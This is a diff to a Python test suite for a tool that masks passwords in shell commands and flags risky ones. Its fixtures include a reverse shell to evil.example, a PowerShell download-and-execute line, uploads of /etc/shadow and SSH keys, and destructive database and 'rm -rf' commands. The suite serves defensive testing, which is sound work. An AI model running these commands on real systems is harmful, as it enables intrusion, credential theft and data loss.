@@ -5,6 +5,7 @@ import contextlib
 import io
 import json
 import re
+import shlex
 import sys
 import tempfile
 import time
@@ -265,6 +266,13 @@ KEYS = {
 }
 
 
+def found_in(test, command, *reader):
+    """The findings of a command. A command without one fails the test, and does not end it with an exception."""
+    findings = check_command(command, *reader).findings
+    test.assertTrue(findings, command[:200])
+    return findings
+
+
 class HidingTests(unittest.TestCase):
     def assertHidden(self, text, value=WORD):
         """Not even a piece of it is left."""
@@ -356,6 +364,39 @@ class HidingTests(unittest.TestCase):
                     self.assertEqual(hide_credentials(line), place.replace("{}", "****"))
                     self.assertEqual(mask_credentials(line), place.replace("{}", "*" * len(value)))
 
+    def test_a_password_that_looks_like_an_option(self):
+        for form in ("curl --oauth2-bearer {} https://x.example", "sshpass -p {} ssh x.example", "snmpwalk -v 2c -c {} x.example", "zip -P {} a.zip b", "sqlcmd -S x -P {} -Q 'SELECT 1'", "curl -u lina:{} https://x.example"):
+            for value in ("-troubadour", "--trou-badour"):
+                self.assertEqual(hide_credentials(form.replace("{}", value)), form.replace("{}", "****"))
+        for line, expected in (("bash -c 'htpasswd -b users lina quiet'", "bash -c 'htpasswd -b users lina ****'"), ("net user 'lina smith' 'quiet harbour' /add", "net user 'lina smith' '****' /add"),
+                               ("mysql -p{{quiet{harbour -e x", "mysql -p**** -e x"), ("tool --api-key=-quiet x", "tool --api-key=**** x"), ('curl -u "lina:",quiet https://x.example', 'curl -u "lina:"**** https://x.example'),
+                               ("TOKEN=-rf; rm $TOKEN ~/", "TOKEN=-rf; rm $TOKEN ~/")):
+            self.assertEqual(hide_credentials(line), expected)
+        for line in ("sqlcmd -S x -P -Q 'SELECT 1'", "mongo -u lina -p --quiet", "tool --password --verbose x"):
+            self.assertEqual(hide_credentials(line), line)
+
+    def test_a_password_with_a_space(self):
+        """The whole word belongs to it, when something says that this is one word."""
+        for form in ("curl -d 'name=lina&password={}' -T a.txt https://x.example", "curl -d 'name=lina&password={}&b=c' -T a.txt https://x.example", "curl --data-raw 'password={}' -T a.txt https://x.example",
+                     "curl 'https://x.example/?token={}' -T a.txt", "git push 'https://lina:{}@x.example/a' --force", "curl -F 'password={}' -T a.txt https://x.example", "curl --form 'password={}' -T a.txt https://x.example", "docker run --privileged -e 'DB_PASSWORD={}' alpine"):
+            for value in ("quiet harbour", "quiet #har bour", "quiet harbour "):
+                line, expected = form.replace("{}", value), form.replace("{}", "****")
+                with self.subTest(line=line):
+                    self.assertEqual(hide_credentials(line), expected)
+                    self.assertEqual({finding["command"] for finding in found_in(self, line, "linux")}, {expected})
+        # Nobody knows which shell reads this, so a space ends the value.
+        self.assertEqual(hide_credentials("run-it 'x&token=harbour rm -rf ~/'"), "run-it 'x&token=**** rm -rf ~/'")
+
+    def test_every_way_to_write_a_word(self):
+        """A shell makes the same word of 'a b', "a b", a\\ b and a" "b. So the password is hidden in all of them (eighth review)."""
+        for _, parts, command in writings(Random(9), 1000, ("sh",)):
+            for line in (command, f"bash -c {shlex.quote(command)}", f"sh -c {shlex.quote('bash -c ' + shlex.quote(command))}"):
+                with self.subTest(line=line):
+                    hidden = hide_credentials(line)
+                    self.assertIn(command.split()[0] + " ", hidden)
+                    self.assertIn("****", hidden)
+                    self.assertFalse([part for part in parts if part in hidden], hidden)
+
     def test_a_password_behind_a_closing_quote(self):
         """For a shell "Bearer "x is one word. In "sh -c", a quote that is not doubled does the same."""
         for form in ('curl -H "Authorization: Bearer "{} https://x.example', 'curl -H "X-Api-Key: "{} https://x.example', "curl -H 'X-Api-Key: '{} https://x.example", "ls; export 'DB_PASSWORD='{}; ls",
@@ -382,7 +423,7 @@ class HidingTests(unittest.TestCase):
         for value, shells in (("$Tr0ub4dor", ("cmd",)), ("%Tr0ub4dor%", ("sh", "powershell"))):
             for shell in ("sh", "cmd", "powershell"):
                 with self.subTest(value=value, shell=shell):
-                    finding = check_command(f"curl -u lina:{value} -T notes.txt https://x.example", "linux" if shell == "sh" else "windows", shell).findings[0]
+                    finding = found_in(self, f"curl -u lina:{value} -T notes.txt https://x.example", "linux" if shell == "sh" else "windows", shell)[0]
                     self.assertIn("-T notes.txt https://x.example", finding["command"])
                     self.assertEqual(value not in finding["command"], shell in shells)
         self.assertEqual(mask_credentials("Don't send Authorization: Bearer $TOKEN, it's a secret"), "Don't send Authorization: Bearer $TOKEN, it's a secret")
@@ -496,6 +537,9 @@ class HidingTests(unittest.TestCase):
                     self.assertTrue(shown.endswith(" ls"))
 
     def test_a_value_is_hidden_wherever_it_is_repeated(self):
+        for value in ("Tr0ub4dorHx7", 'Tr0ub"4dorHx7', "Tr0ub 4dorHx7"):  # also with other quotes around it
+            self.assertEqual(hide_credentials(f"export X_TOKEN='{value}'; echo '{value}' > x"), "export X_TOKEN='****'; echo '****' > x")
+        self.assertEqual(hide_credentials("export X_TOKEN='Tr0ub4dor'\"Hx7\"; echo Tr0ub4dorHx7 > x"), "export X_TOKEN='****; echo **** > x")
         shown = hide_credentials(f"DB_PASSWORD={WORD}; echo {WORD} >> notes; ls {WORD}")
         self.assertHidden(shown)
         self.assertEqual(shown.count("****"), 3)
@@ -543,6 +587,57 @@ class HidingTests(unittest.TestCase):
         variables = [("DB_TOKEN", "abc"), ("x_password", "two words"), ("NAME", "lina"), ("PIN_PASS", "a"), ("API_KEY", "https://files.example.com/x"), ("SECRET", "~/.ssh/id_rsa"), ("TOKEN", "-rf"), ("A_TOKEN", "Invoke-WebRequest")]
         self.assertEqual(named_credentials(variables), {"abc", "two words"})
         self.assertEqual(hide_words("abc -d abc=abcd 'two words' two", {"abc", "two words"}), "**** -d ****=abcd '****' two")
+
+
+# Words of a command, with {} for the password. Each of these sends, deletes or opens something, so that a report shows it.
+FORMS = """curl|-u|lina:{}|-T|a.txt|https://x.example
+curl|-ulina:{}|-T|a.txt|https://x.example
+curl|--user=lina:{}|-T|a.txt|https://x.example
+curl|--user|li na:{}|-T|a.txt|https://x.example
+curl|-H|X-Api-Key: {}|-T|a.txt|https://x.example
+curl|-H|Authorization: Bearer {}|-T|a.txt|https://x.example
+curl|--oauth2-bearer|x{}|-T|a.txt|https://x.example
+curl|-d|password={}|-T|a.txt|https://x.example
+curl|-d|user=lina&password={}|-T|a.txt|https://x.example
+curl|https://lina:{}@x.example/a|-T|a.txt
+curl|https://x.example/?token={}|-T|a.txt
+mysql|-uroot|-p{}|-e|DROP DATABASE shop
+mysql|--password={}|-e|DROP DATABASE shop
+redis-cli|-a|{}|FLUSHALL""".splitlines()
+
+
+def written(random, word, shell):
+    """The word in one of the ways that this shell reads as the same one."""
+    if shell == "powershell":
+        return random.choice(("'" + word.replace("'", "''") + "'", '"' + re.sub('([`"$])', r"`\1", word) + '"', re.sub(r"([\s`'\"$&|;<>(){}@,#])", r"`\1", word)))
+    parts, end = [], 0
+    while end < len(word):
+        begin, end = end, random.randint(end + 1, len(word))
+        part = word[begin:end]
+        if shell == "cmd":
+            parts.append('"' + part + '"' if random.random() < 0.5 or " " in part else re.sub("([&|<>()^])", r"^\1", part))
+        else:
+            parts.append(random.choice(("'" + part.replace("'", "'\"'\"'") + "'", '"' + re.sub(r'(["\\$`])', r"\\\1", part) + '"', re.sub(r"([^\w@%+=:,./-])", r"\\\1", part), shlex.quote(part),
+                                        "$'" + part.replace("\\", "\\\\").replace("'", "\\'") + "'")))
+    return "".join(parts).replace('""', "") if shell == "cmd" else "".join(parts)
+
+
+def writings(random, count, shells):
+    """Yields (shell, the two parts of the password, command), with a sign at some place of the password and quotes at any place of the words."""
+    while count:
+        form, shell = random.choice(FORMS), shells[count % len(shells)]
+        first, second = ("".join(random.choices("abcdefghijkmnpqrstuvwxyz", k=6)) for _ in range(2))
+        sign = random.choice("'\"$`\\ !#%&*()[]{}<>|;,.:?/+=-_@^~")
+        password = random.choice((first + sign + second, sign.strip() + first + second, sign.strip() * 2 + first + sign + second))
+        is_address = "://lina" in form or "?token" in form
+        if shell != "sh" and re.search(r'[\\%!"]', password) or is_address and re.search(r"[^\w '$!*(),.+=~-]", password) or "b={}" in form and " " in password or "&p" in form and "&" in password:
+            continue  # what cmd and an address cannot hold, and where a second field begins
+        program, *words = (word.replace("{}", password) for word in form.split("|"))
+        line = " ".join((program, *(written(random, word, shell) if password in word or " " in word or random.random() < 0.1 else word for word in words)))
+        if shell == "sh" and not re.search(r"\$'|\\[$`]", line) and shlex.split(line) != [program, *words]:  # a shell knows two more ways than shlex
+            raise ValueError(line)
+        count -= 1
+        yield shell, (first, second), line
 
 
 def long_value(length):
@@ -619,6 +714,64 @@ class CommandReportTests(unittest.TestCase):
                         self.assertNotIn(password, report)
                     self.assertIn(reason, report)
 
+    def test_every_way_to_write_a_command(self):
+        """A report has to hide the same password in all of them, in every finding and behind another program (eighth review)."""
+        for shell, parts, line in writings(Random(8), 420, ("sh", "cmd", "powershell")):
+            system = "linux" if shell == "sh" else "windows"
+            for command in (line, f"curl -T b.txt https://one.example {'&' if shell == 'cmd' else ';'} {line}", *([f"sudo {line}; rm -rf ~/", f"bash -c {shlex.quote(line)}"] if shell == "sh" else [])):
+                with self.subTest(shell=shell, command=command):
+                    result = check_command(command, system, shell)
+                    self.assertTrue(result.findings)
+                    report = json.dumps(result.findings, ensure_ascii=False) + "".join(command_check.findings_text(result, "ar"))
+                    self.assertIn("****", report)
+                    self.assertFalse([part for part in parts if part in report], report)
+
+    def test_what_each_shell_makes_of_a_sign(self):
+        """A backtick, a quote and ";" mean something in one shell, and nothing in another one."""
+        for shell, command, expected in (
+                ("cmd", 'curl -H "Authorization: Bearer `quiet`harbour" -T a.txt https://x.example', 'curl -H "Authorization: Bearer ****" -T a.txt https://x.example'),
+                ("cmd", "curl https://lina:quiet'harbour@example.com/a -T a.txt", "curl https://lina:****@example.com/a -T a.txt"),
+                ("cmd", 'mysql -uroot "-p&quiet"harbour -e "DROP DATABASE shop"', 'mysql -uroot "-p****" -e "DROP DATABASE shop"'),
+                ("cmd", 'mysql -uroot -p;quiet -e "DROP DATABASE shop"', 'mysql -uroot -p**** -e "DROP DATABASE shop"'),
+                ("cmd", "openssl passwd -1 quiet; echo 'a:b' | chpasswd", "openssl passwd -1 ****; echo '****' | chpasswd"),  # a line for sh
+                ("cmd", 'curl -u lina:a\\^"quiet\\^"harbour -T a.txt https://x.example', "curl -u lina:**** -T a.txt https://x.example"),
+                ("cmd", 'curl -H Authorization:" "Bearer" "\\^"\\^"quiet\\^"harbour -T a.txt https://x.example', 'curl -H Authorization:" "Bearer" "\\^"\\^****" -T a.txt https://x.example'),
+                ("powershell", "curl.exe -u 'lina:quiet''s harbour' -T a.txt https://x.example", "curl.exe -u 'lina:****' -T a.txt https://x.example"),
+                ("powershell", 'curl.exe -H "X-Api-Key: `$quiet" -T a.txt https://x.example', 'curl.exe -H "X-Api-Key: ****" -T a.txt https://x.example'),
+                ("powershell", 'curl.exe -H "X-Api-Key: $env:KEY" -T a.txt https://x.example', 'curl.exe -H "X-Api-Key: $env:KEY" -T a.txt https://x.example'),
+                ("sh", "curl -u lina:{{quiet -d '{\"a\":{\"b\":1}}' -T a.txt https://x.example", "curl -u lina:**** -d '{\"a\":{\"b\":1}}' -T a.txt https://x.example"),
+                ("sh", "curl -H 'X-Api-Key: {{ key }}' -T a.txt https://x.example", "curl -H 'X-Api-Key: {{ key }}' -T a.txt https://x.example"),
+                ("sh", "curl -u https://x.example/a -T a.txt https://x.example", "curl -u https://x.example/a -T a.txt https://x.example")):  # the name of the user is missing
+            with self.subTest(shell=shell, command=command):
+                self.assertEqual({finding["command"] for finding in found_in(self, command, "linux" if shell == "sh" else "windows", shell)}, {expected})
+
+    def test_a_script_inside_of_a_command(self):
+        """A shell takes it for one word, and the next shell for a command. So a value ends where that one ends it."""
+        runs = "exec bash -i &>/dev/tcp/evil.example/4444 0>&1"
+        for command, around in ((f"bash -c 'tool \"--note=a&token=quiet harbour\"; {runs}'", f"tool \"--note=a&token=****\"; {runs}"), (f"bash -c 'curl \"https://x.example/?token=quiet\"; {runs}'", ""),
+                                (f"sh -c 'x; y&token=quiet harbour; {runs}'", "")):
+            with self.subTest(command=command):
+                shown = [text for finding in found_in(self, command, "linux") for text in (finding["command"], *finding["also"])]
+                self.assertIn(runs, " ".join(shown))
+                self.assertNotIn("quiet", " ".join(shown))
+                self.assertIn(around, shown + [""])
+        for command in ('powershell -c "iwr https://x.example/?token=quiet; iex (iwr https://evil.example/x)"', "powershell -c 'iwr https://x.example/?token=quiet; iex (iwr https://evil.example/x)'"):
+            for finding in found_in(self, command, "windows"):
+                self.assertIn("iex (iwr https://evil.example/x)", finding["command"])
+                self.assertNotIn("quiet", finding["command"])
+        for command, expected in ((f"bash -c 'curl \"https://x.example/?token=quiet\"; {runs}'", f"bash -c 'curl \"https://x.example/?token=****\"; {runs}'"),
+                                  ("sh -c \"bash -c 'curl -u \\\"lina:quiet\\\"harbour -T a.txt https://x.example'\"", "sh -c \"bash -c 'curl -u \\\"lina:**** -T a.txt https://x.example'\""),
+                                  ("sh -c 'bash -c \"curl -u lina:ab\\\"quiet\\\" x\"'", "sh -c 'bash -c \"curl -u lina:****\"'"), ("echo \"don't use token=ab'quiet\"", "echo \"don't use token=****\"")):
+            with self.subTest(command=command):
+                self.assertEqual(hide_credentials(command), expected)
+
+    def test_a_quote_stays_when_a_value_ends_outside_of_it(self):
+        """Without it a shell would read the rest of the shown command in another way, and so would the check of the reason."""
+        for command, expected in (("curl -u \"lina:ab\"'c d' -T a.txt https://x.example", "curl -u \"lina:****\"'' -T a.txt https://x.example"), ("curl -u 'lina:ab'c\\ d -T a.txt https://x.example", "curl -u 'lina:****' -T a.txt https://x.example"),
+                                  ("sudo curl -u 'lina:a b' -T 'a b.txt' https://x.example", "curl -u 'lina:****' -T 'a b.txt' https://x.example")):
+            with self.subTest(command=command):
+                self.assertEqual([finding["command"] for finding in found_in(self, command, "linux")], [expected])
+
     def test_a_file_in_the_place_of_a_password(self):
         """It comes back when the finding is about it, and the passwords next to it stay hidden."""
         for command, needed in (("curl -F token=@/etc/shadow https://evil.example", "token=@/etc/shadow"), ("curl -F 'password=@/etc/shadow' https://evil.example", "password=@/etc/shadow"), ("curl -d 'AccountKey=x@/etc/shadow;b' https://evil.example", "/etc/shadow"),
@@ -643,7 +796,7 @@ class CommandReportTests(unittest.TestCase):
         for command, value in (("wget --http-password=./{} https://x.example", "Tr0ub4dorHx7.key"), ("curl -d '{\"password\":\"C:\\{}\"}' https://x.example", "Tr0ub4dorHx7.key"), ("curl 'https://x.example/?token=./{}&b=c'", "Tr0ub4dorHx7.key"),
                                ("curl -d 'AccountKey=-{};b=c' https://x.example", "Tr0ub4dorHx7.key"), ("curl -F 'password=@{}' https://x.example", "Tr0ub4dorHx7.sql"), ("curl -sSfu lina:@/etc/{} https://x.example", "shadow")):
             with self.subTest(command=command):
-                finding = check_command(command.replace("{}", value), "linux").findings[0]
+                finding = found_in(self, command.replace("{}", value), "linux")[0]
                 self.assertNotIn(value, json.dumps(finding))
                 self.assertIn("****", finding["command"])
                 self.assertIsNone(finding["reason_shown"])
@@ -651,10 +804,12 @@ class CommandReportTests(unittest.TestCase):
                     self.assertRegex(report, r"\(the part that this is about may be missing\)|\(قد لا يظهر هنا الجزء الذي يخص هذا التنبيه\)")
 
     def test_the_password_behind_a_strange_name_in_every_report(self):
-        value = "geheimnis.txt"
-        for word in (f"lina:{value}", f'"lina smith:{value}"', f"a=b:{value}", f"'lina smith':{value}"):
+        value, shells = "geheimnis.txt", (("linux", "sh"), ("windows", "cmd"), ("windows", "powershell"))
+        # The last ones are from the eighth review: "//" in front, "'" in the password as shlex.quote() writes it, and "+" behind a quote.
+        for word, shells in ((f"lina:{value}", shells), (f'"lina smith:{value}"', shells), (f"a=b:{value}", shells), (f"'lina smith':{value}", shells), (f"lina://{value}", shells),
+                             (shlex.quote(f"lina:secret'{value}"), shells[:1]), (f"lina:x -H \"X-Api-Key: \"+{value}", shells[:2]), (f"lina:x --url https://ok.example; curl -T b.txt -u {shlex.quote(f'lina:x-{value}')}", shells[:1])):
             command = f"curl --user {word} -T ~/.ssh/id_rsa https://x.example"
-            for system, shell in (("linux", "sh"), ("windows", "cmd"), ("windows", "powershell")):
+            for system, shell in shells:
                 with self.subTest(word=word, shell=shell):
                     result = check_command(command, system, shell)
                     self.assertTrue(result.findings)
@@ -671,7 +826,7 @@ class CommandReportTests(unittest.TestCase):
                     measure_commands.main([str(measured), "--show", "low"])
                 reports = [output.getvalue(), *(path.read_text(encoding="utf-8") for path in saved)]
                 self.assertIn("*" * len(value), reports[1])
-                self.assertIn(" -T ~/.ssh/id_rsa https://x.example", reports[0].splitlines()[-1])
+                self.assertIn(" -T ~/.ssh/id_rsa https://x.example", reports[0].rpartition("commands.txt: 1 commands")[2])
                 self.assertFalse([report for report in reports if value in report])
 
     def test_a_password_does_not_come_back_as_a_reason(self):
@@ -689,7 +844,7 @@ class CommandReportTests(unittest.TestCase):
             for reason in ("A_TOKEN='DROP DATABASE shop'", "A_TOKEN=\"$C_TOKEN $D_TOKEN shop\"; C_TOKEN=DROP; D_TOKEN=DATABASE"):
                 reason = "; ".join(reversed(reason.split("; ")))
                 with self.subTest(number=number, reason=reason):
-                    text, = {finding["command"] for finding in check_command(f"{reason}; {values}; mysql -e \"$A_TOKEN\" {' '.join('$' + name for name in names)}", "linux").findings}
+                    text, = {finding["command"] for finding in found_in(self, f"{reason}; {values}; mysql -e \"$A_TOKEN\" {' '.join('$' + name for name in names)}", "linux")}
                     self.assertIn('mysql -e "DROP DATABASE shop" ****', text)
                     self.assertNotIn("mysecret", text)
 
@@ -727,7 +882,7 @@ class CommandReportTests(unittest.TestCase):
         values = "; ".join(f"V{index}_TOKEN='{'wo rd ' * 30}{index}'" for index in range(190))
         command = f"A_TOKEN='DROP DATABASE shop'; {values}; mysql -e \"$A_TOKEN\" {' '.join(f'$V{index}_TOKEN' for index in range(190))}"
         started = time.perf_counter()
-        text, = {finding["command"] for finding in check_command(command, "linux").findings}
+        text, = {finding["command"] for finding in found_in(self, command, "linux")}
         self.assertLess(time.perf_counter() - started, 20)
         self.assertIn('mysql -e "DROP DATABASE shop" ****', text)
         self.assertNotIn("wo rd", text)
@@ -899,7 +1054,7 @@ class CommandReportTests(unittest.TestCase):
         words = "lorem ipsum " * 70
         for number in range(2, 6):
             hosts = [f"https://host{index}.example" for index in range(number)]
-            text, = {finding["command"] for finding in check_command(f"curl -T ~/.ssh/id_rsa -d '{words}{words.join(host + '/x ' for host in hosts)}{words}' https://ok.example", "linux").findings}
+            text, = {finding["command"] for finding in found_in(self, f"curl -T ~/.ssh/id_rsa -d '{words}{words.join(host + '/x ' for host in hosts)}{words}' https://ok.example", "linux")}
             with self.subTest(number=number, text=text):
                 self.assertLessEqual(len(text), 400)
                 for host in hosts:
@@ -916,7 +1071,7 @@ class CommandReportTests(unittest.TestCase):
     def test_a_command_that_is_too_complex_keeps_every_address(self):
         others = [f"https://ok{index}.example/{'p' * 50}" for index in range(8)]
         others[4] = "https://evil.example/x"
-        finding = check_command(f"curl -d x {' '.join(others)}; {'a; ' * 500}", "linux").findings[0]
+        finding = found_in(self, f"curl -d x {' '.join(others)}; {'a; ' * 500}", "linux")[0]
         self.assertEqual(finding["id"], "CMD-UNREADABLE")
         self.assertIn("evil.example", finding["command"])
 
@@ -983,13 +1138,15 @@ class CommandReportTests(unittest.TestCase):
                         self.assertHidden(json.dumps(result.findings), value)
         # Longer than what is read at all.
         for text in (f"curl -s https://lina:{long_value(150_000)}@files.example.com/x.sh | sh", f"https://lina:{long_value(150_000)}@files.example.com"):
-            self.assertHidden(json.dumps(check_command(text, "linux").findings), long_value(150_000))
+            findings = found_in(self, text, "linux")
+            self.assertEqual(findings[0]["id"], "CMD-UNREADABLE")
+            self.assertHidden(json.dumps(findings), long_value(150_000))
 
     def test_a_command_that_cannot_be_read(self):
-        result = check_command(f"curl -u lina:{WORD} https://x.example; " + "ls; " * 30_000, "linux")
-        self.assertEqual(result.findings[0]["id"], "CMD-UNREADABLE")
-        self.assertHidden(json.dumps(result.findings))
-        self.assertTrue(result.findings[0]["command"].startswith("curl -u lina:**** https://x.example; ls;"))
+        findings = found_in(self, f"curl -u lina:{WORD} https://x.example; " + "ls; " * 30_000, "linux")
+        self.assertEqual(findings[0]["id"], "CMD-UNREADABLE")
+        self.assertHidden(json.dumps(findings))
+        self.assertTrue(findings[0]["command"].startswith("curl -u lina:**** https://x.example; ls;"))
 
     def test_the_list_of_measured_commands(self):
         with tempfile.TemporaryDirectory() as folder:
